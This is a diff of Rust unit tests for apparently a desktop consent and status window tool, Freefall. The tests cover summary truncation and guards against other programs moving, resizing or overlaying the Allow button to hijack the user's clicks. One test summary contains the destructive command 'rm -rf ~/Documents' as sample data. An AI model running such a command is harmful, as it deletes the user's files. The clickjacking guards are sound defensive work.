+        let whole = cut_middle("press a ... b", KEEP_TAIL, |_| true);
+        assert_eq!(cut_notice(&whole), None);
+        // One of each, and large counts, in plain words.
+        let one = Cut {
+            shown: String::new(),
+            hidden_chars: 1,
+            hidden_breaks: 1,
+        };
+        assert_eq!(
+            cut_notice(&one).as_deref(),
+            Some("Not shown: 1 character, 1 line break.")
+        );
+        assert_eq!(grouped(0), "0");
+        assert_eq!(grouped(999), "999");
+        assert_eq!(grouped(1000), "1,000");
+        assert_eq!(grouped(1_234_567), "1,234,567");
     }
 
     #[test]
@@ -2338,7 +3079,7 @@ mod tests {
             let code = c as u32;
             assert_eq!(summary_text(&format!("type a{c}b")), "type ab", "U+{code:04X}");
             assert_eq!(one_line(&format!("a{c}b"), 10), "ab", "U+{code:04X}");
-            assert_eq!(status_line(&format!("a{c}b"), true), "ab", "U+{code:04X}");
+            assert_eq!(status_line(&format!("a{c}b")), "ab", "U+{code:04X}");
             assert_eq!(visible(&format!("a{c}\nb")), "a\nb", "U+{code:04X}");
         }
         // What shows stays as it is: accents, other scripts, emoji.
@@ -2362,12 +3103,18 @@ mod tests {
                        (the focused element is unknown)";
         let eight = |text: &str| lines_at(text, 40) <= SUMMARY_LINES;
         assert!(!eight(summary), "more than eight lines");
-        let shown = fit_middle(&summary_text(summary), KEEP_TAIL, eight);
-        assert!(eight(&shown), "{shown}");
+        let cut = cut_middle(&summary_text(summary), KEEP_TAIL, eight);
+        let shown = &cut.shown;
+        assert!(eight(shown), "{shown}");
         assert!(shown.contains(CUT_MARK), "never a silent cut: {shown}");
         assert!(
             shown.ends_with("\nrm -rf ~/Documents (the focused element is unknown)"),
             "{shown}"
+        );
+        let notice = cut_notice(&cut).unwrap();
+        assert!(
+            notice.contains(" line break"),
+            "the hidden Returns are counted: {notice}"
         );
     }
 
@@ -2376,21 +3123,16 @@ mod tests {
         let tail = " (the focused element is unknown) (held: shift)";
         let summary = format!("type \"{}\"{tail}", "word ".repeat(130));
         assert!(summary.chars().count() > 700);
-        // At most SUMMARY_MAX characters first: the end stays.
-        let text = summary_text(&summary);
-        assert!(text.chars().count() <= SUMMARY_MAX, "{text}");
-        assert!(text.starts_with("type \"word word"), "{text}");
-        assert!(text.contains(" ... ") && text.ends_with(tail), "{text}");
-        // Then eight lines of 50 characters: the end still stays.
+        // Eight lines of 50 characters: the start and the end stay.
         let eight = |text: &str| lines_at(text, 50) <= SUMMARY_LINES;
-        let shown = fit_middle(&text, KEEP_TAIL, eight);
+        let shown = fit_middle(&summary_text(&summary), KEEP_TAIL, eight);
         assert!(eight(&shown), "{shown}");
         assert!(shown.starts_with("type \"word word"), "{shown}");
         assert!(shown.contains(" ... ") && shown.ends_with(tail), "{shown}");
         assert!(shown.chars().count() > 300, "as much of the start as fits: {shown}");
         // A word too long for a line (a URL) is cut the same way.
         let url = format!("open https://example.com/{} (target: Chrome)", "a".repeat(700));
-        let text = summary_text(&url);
+        let text = fit_middle(&summary_text(&url), KEEP_TAIL, eight);
         assert!(text.starts_with("open https://example.com/aaa"), "{text}");
         assert!(
             text.contains(CUT_MARK) && text.ends_with("aaa (target: Chrome)"),
@@ -2683,11 +3425,230 @@ mod tests {
         assert_eq!(clicks(), [(window.hwnd, ID_ALLOW)]);
         assert_eq!(CLICK_IN_FLIGHT.get(), None, "in flight only while it is delivered");
         // To its own window only, and only while it is in flight.
-        let delivering = InFlight::new(allow);
+        let delivering = InFlight::new(allow, false);
         assert!(own_click(window.hwnd, allow));
         assert!(!own_click(other.hwnd, allow), "not that window's button");
         drop(delivering);
         assert!(!own_click(window.hwnd, allow));
+    }
+
+    fn rect(left: i32, top: i32, width: i32, height: i32) -> RECT {
+        RECT {
+            left,
+            top,
+            right: left + width,
+            bottom: top + height,
+        }
+    }
+
+    fn change(to: RECT, flags: u32) -> Change {
+        Change {
+            flags,
+            to,
+            into_topmost: false,
+        }
+    }
+
+    #[test]
+    fn another_program_cannot_move_a_window_under_the_pointer() {
+        // rr-safety-window-move-redirects-real-clicks: SetWindowPos by
+        // another program, as WM_WINDOWPOSCHANGING describes it.
+        let home = rect(600, 80, 360, 160);
+        let settled = Placed {
+            home: Some(home),
+            ..Placed::default()
+        };
+        let both = SWP_NOMOVE.0 | SWP_NOSIZE.0;
+        for kind in [Kind::Consent, Kind::Status, Kind::Confirm] {
+            // Slid one button width left, or under the pointer, or resized.
+            let slid = change(rect(500, 80, 360, 160), 0);
+            assert_eq!(refused_change(kind, slid, settled), SWP_NOMOVE.0, "{kind:?}");
+            assert_eq!(
+                refused_change(kind, change(rect(5, 5, 9, 9), 0), settled),
+                both,
+                "{kind:?}"
+            );
+            assert_eq!(
+                refused_change(kind, change(rect(10, 10, 0, 0), SWP_NOSIZE.0), settled),
+                SWP_NOMOVE.0,
+                "{kind:?}"
+            );
+            assert_eq!(
+                refused_change(kind, change(rect(600, 80, 900, 900), SWP_NOMOVE.0), settled),
+                SWP_NOSIZE.0,
+                "{kind:?}"
+            );
+            // Where it settled, or nothing to move: nothing refused.
+            assert_eq!(refused_change(kind, change(home, 0), settled), 0, "{kind:?}");
+            assert_eq!(
+                refused_change(kind, change(RECT::default(), both), settled),
+                0,
+                "{kind:?}"
+            );
+            // Freefall's own change goes through.
+            let ours = Placed { ours: true, ..settled };
+            assert_eq!(refused_change(kind, change(rect(5, 5, 9, 9), 0), ours), 0, "{kind:?}");
+            // Minimized, it shows nothing to click; restored, it goes back
+            // where it settled.
+            let minimized = change(rect(MINIMIZED_AT.0, MINIMIZED_AT.1, 160, 28), 0);
+            assert_eq!(refused_change(kind, minimized, settled), 0, "{kind:?}");
+            // Before it ever settled, only Freefall places it.
+            let new = Placed::default();
+            assert_eq!(refused_change(kind, change(home, 0), new), both, "{kind:?}");
+        }
+        // The user's own caption drag moves the consent and the status
+        // windows; a confirmation has no caption to drag.
+        let dragged = Placed {
+            dragged: true,
+            ..settled
+        };
+        let elsewhere = change(rect(100, 300, 360, 160), 0);
+        assert_eq!(refused_change(Kind::Consent, elsewhere, dragged), 0);
+        assert_eq!(refused_change(Kind::Status, elsewhere, dragged), 0);
+        assert_eq!(refused_change(Kind::Confirm, elsewhere, dragged), SWP_NOMOVE.0);
+        // While minimized, it shows nothing to click.
+        let iconic = Placed {
+            iconic: true,
+            ..settled
+        };
+        assert_eq!(refused_change(Kind::Status, elsewhere, iconic), 0);
+        // It may come forward, but not into the windows that stay on top.
+        let forward = change(home, SWP_NOMOVE.0 | SWP_NOSIZE.0);
+        assert_eq!(refused_change(Kind::Status, forward, settled), 0);
+        let on_top = Change {
+            into_topmost: true,
+            ..forward
+        };
+        assert_eq!(refused_change(Kind::Status, on_top, settled), SWP_NOZORDER.0);
+        assert_eq!(refused_change(Kind::Confirm, on_top, settled), 0, "already on top");
+        // The pill takes no click: never guarded.
+        assert_eq!(refused_change(Kind::Pill, elsewhere, settled), 0);
+    }
+
+    #[test]
+    fn a_window_that_moves_or_comes_forward_starts_its_half_second_again() {
+        let still = SWP_NOMOVE.0 | SWP_NOSIZE.0 | SWP_NOZORDER.0;
+        assert!(!restarts_settle(still), "nothing changed");
+        assert!(!restarts_settle(still | SWP_NOACTIVATE.0));
+        assert!(restarts_settle(SWP_NOSIZE.0 | SWP_NOZORDER.0), "moved");
+        assert!(restarts_settle(SWP_NOMOVE.0 | SWP_NOZORDER.0), "resized");
+        assert!(restarts_settle(SWP_NOMOVE.0 | SWP_NOSIZE.0), "came forward");
+        assert!(restarts_settle(still | SWP_SHOWWINDOW.0), "showed");
+        // A click within the half second after the move does nothing.
+        let shown = Instant::now();
+        let mut window = Window {
+            hwnd: HWND(8 as *mut _),
+            shown,
+        };
+        let moved = shown + Duration::from_secs(60);
+        window.moved(HWND(16 as *mut _), moved);
+        assert_eq!(window.shown, shown, "another window's move");
+        window.moved(window.hwnd, moved);
+        assert_eq!(window.shown, moved);
+        let click = moved + Duration::from_millis(SETTLE_MS - 1);
+        assert!(!accept_click(0, ms_between(window.shown, click)));
+        assert!(accept_click(
+            0,
+            ms_between(window.shown, click + Duration::from_millis(1))
+        ));
+        window.moved(window.hwnd, shown);
+        assert_eq!(window.shown, moved, "an older move changes nothing");
+        window.hwnd = HWND::default();
+    }
+
+    #[test]
+    fn allow_and_resume_take_no_click_through_another_programs_window() {
+        let me = 7;
+        let button = rect(100, 100, 88, 28);
+        let over = |pid, see_through, rect| Above {
+            pid,
+            shown: true,
+            see_through,
+            rect,
+        };
+        // A click-through overlay with other words over the button.
+        assert!(covered(button, &[over(9, true, rect(0, 0, 1920, 1080))], me));
+        assert!(
+            covered(button, &[over(9, true, rect(180, 120, 50, 50))], me),
+            "a corner"
+        );
+        // Freefall's own windows (the pill), one that does not show, one
+        // beside the button, and an ordinary window, which would take the
+        // click itself: none.
+        assert!(!covered(button, &[over(me, true, rect(0, 0, 1920, 1080))], me));
+        let hidden = Above {
+            shown: false,
+            ..over(9, true, rect(0, 0, 1920, 1080))
+        };
+        assert!(!covered(button, &[hidden], me));
+        assert!(
+            !covered(button, &[over(9, true, rect(188, 100, 50, 28))], me),
+            "touching"
+        );
+        assert!(!covered(button, &[over(9, false, rect(0, 0, 1920, 1080))], me));
+        assert!(!covered(button, &[], me));
+    }
+
+    #[test]
+    fn a_hidden_window_keeps_its_place_unless_freefall_moves_it() {
+        // The guard's wiring, on this test's own hidden window: a move that
+        // is not Freefall's is refused; Freefall's own moves it, and its
+        // half second starts again.
+        let (window, _) = hidden_consent();
+        let place_of = |hwnd| {
+            let mut r = RECT::default();
+            // SAFETY: a plain query on this test's own window.
+            unsafe { GetWindowRect(hwnd, &mut r) }.unwrap();
+            r
+        };
+        let flags = SWP_NOZORDER | SWP_NOACTIVATE;
+        // SAFETY: this test's own hidden window, on its thread.
+        let move_to = |x, y| unsafe { SetWindowPos(window.hwnd, None, x, y, 200, 100, flags) }.unwrap();
+        let before = place_of(window.hwnd);
+        own(|| move_to(40, 50));
+        let home = place_of(window.hwnd);
+        assert_eq!((home.left, home.top, home.right - home.left), (40, 50, 200));
+        assert_ne!(home, before);
+        let moved = EVENTS.with(|q| {
+            q.borrow_mut()
+                .drain(..)
+                .any(|e| matches!(e, Event::Moved { window: w, .. } if w == window.hwnd))
+        });
+        assert!(moved, "its half second starts again");
+        move_to(300, 400);
+        assert_eq!(place_of(window.hwnd), home, "another program's move is refused");
+        // SAFETY: as above.
+        unsafe { SetWindowPos(window.hwnd, None, 0, 0, 900, 900, SWP_NOMOVE | flags) }.unwrap();
+        assert_eq!(place_of(window.hwnd), home, "and so is its size");
+        own(|| move_to(60, 70));
+        assert_eq!((place_of(window.hwnd).left, place_of(window.hwnd).top), (60, 70));
+        assert_eq!(OWN_PLACING.get(), 0, "Freefall's own change is over");
+    }
+
+    #[test]
+    fn only_the_users_press_on_the_caption_moves_a_window() {
+        // WM_SYSCOMMAND: any program can post one. A move needs a mouse
+        // button down in the window's own input state (its caption pressed);
+        // sizing and maximizing never happen; only the status window
+        // minimizes.
+        use SystemCommand::{Default, Drag, Ignored};
+        for kind in [Kind::Consent, Kind::Status] {
+            assert_eq!(system_command_is(SC_MOVE, kind, true), Drag, "{kind:?}");
+            assert_eq!(system_command_is(SC_MOVE, kind, false), Ignored, "{kind:?}: posted");
+        }
+        assert_eq!(system_command_is(SC_MOVE, Kind::Confirm, true), Ignored, "no caption");
+        for kind in [Kind::Consent, Kind::Status, Kind::Confirm] {
+            assert_eq!(system_command_is(SC_SIZE, kind, true), Ignored, "{kind:?}");
+            assert_eq!(system_command_is(SC_MAXIMIZE, kind, true), Ignored, "{kind:?}");
+        }
+        assert_eq!(system_command_is(SC_MINIMIZE, Kind::Status, false), Default);
+        assert_eq!(system_command_is(SC_MINIMIZE, Kind::Consent, true), Ignored);
+        assert_eq!(system_command_is(SC_MINIMIZE, Kind::Confirm, true), Ignored);
+        // SC_CLOSE (the X): the default handling, which sends WM_CLOSE.
+        assert_eq!(system_command_is(0xF060, Kind::Confirm, false), Default);
+        // The low bits (HTCAPTION for a caption drag) are not the command.
+        let (hwnd, drag) = (HWND::default(), WPARAM((SC_MOVE | 2) as usize));
+        assert_eq!(system_command(hwnd, drag, LPARAM(0), Kind::Confirm), Some(LRESULT(0)));
     }
 
     #[test]
